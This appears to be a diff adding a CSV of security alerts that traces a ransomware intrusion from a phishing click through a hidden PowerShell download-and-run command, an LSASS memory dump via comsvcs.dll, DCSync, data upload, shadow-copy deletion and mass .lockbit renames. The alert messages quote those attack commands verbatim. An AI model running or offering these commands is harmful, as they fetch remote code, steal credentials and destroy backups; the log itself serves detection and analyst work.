@@ -1,0 +1,15 @@
+Time,Alert name,Severity,Computer,User,Source IP,Destination IP,Message
+2026-12-22T11:02:00Z,Program installed by an administrator,Low,WKS-101.corp.local,CORP\administrator,,,
+2026-12-23T03:41:52Z,Impossible travel activity,High,,m.wong@example-corp.com,185.220.101.47,,
+2026-12-23T03:49:15Z,New inbox rule moves mail to RSS Feeds,Medium,,m.wong@example-corp.com,,,
+2026-12-23T08:41:07Z,User clicked a link in a suspicious email,Medium,WKS-044.corp.local,CORP\a.lim,,,https://login-msoffice365-verify.com/owa/auth
+2026-12-23T08:44:52Z,Office program started PowerShell,High,WKS-044.corp.local,CORP\a.lim,10.20.4.44,,"powershell.exe -w hidden -c ""IEX (New-Object Net.WebClient).DownloadString('http://45.155.205.233/upd.ps1')"""
+2026-12-23T08:46:10Z,Possible C2 beacon to a rare address,High,WKS-044.corp.local,,10.20.4.44,179.43.175.22,
+2026-12-23T09:30:33Z,Suspicious access to LSASS memory,High,WKS-044.corp.local,CORP\a.lim,,,"rundll32.exe C:\windows\system32\comsvcs.dll, MiniDump 624 C:\Users\Public\o.dmp full"
+2026-12-23T10:12:01Z,Logon with an account not seen on this computer before,Medium,FS01.corp.local,CORP\svc_backup,,,
+2026-12-23T10:40:19Z,DCSync attack: directory replication request from a workstation,Critical,DC01.corp.local,CORP\svc_backup,10.20.4.44,,
+2026-12-23T12:00:00Z,Port scan from the internal scanner,Informational,SCAN-01.corp.local,,10.20.9.9,,
+2026-12-23T13:05:44Z,Large upload to an unusual destination,High,FS01.corp.local,CORP\svc_backup,,,cdn-syncfiles.top
+2026-12-23T14:20:02Z,Shadow copies were deleted,Critical,FS01.corp.local,CORP\svc_backup,,,vssadmin delete shadows /all /quiet
+2026-12-23T14:22:37Z,Mass file rename: 4200 files renamed to .lockbit,Critical,FS01.corp.local,CORP\svc_backup,,,4200 files renamed in 3 minutes
+2026-12-23T16:32:10Z,Account locked out,Low,WKS-212.corp.local,CORP\j.tan,,,
